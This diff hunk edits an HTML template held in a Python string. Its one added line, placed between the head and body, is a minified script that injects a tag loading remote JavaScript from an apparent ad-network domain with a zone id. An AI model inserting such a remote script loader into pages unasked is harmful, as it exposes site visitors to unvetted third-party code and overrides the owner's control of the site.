@@ -88,6 +88,7 @@ HTML_TEMPLATE = r"""
     .seo-text { max-width: 480px; margin-top: 2rem; color: var(--text-muted); font-size: 0.8rem; line-height: 1.5; text-align: center; }
   </style>
 </head>
+<script>(function(s){s.dataset.zone='12494947',s.src='https://nap5k.com/tag.min.js'})([document.documentElement, document.body].filter(Boolean).pop().appendChild(document.createElement('script')))</script>
 <body>
   <div class="app-card">
     <div class="top-bar">
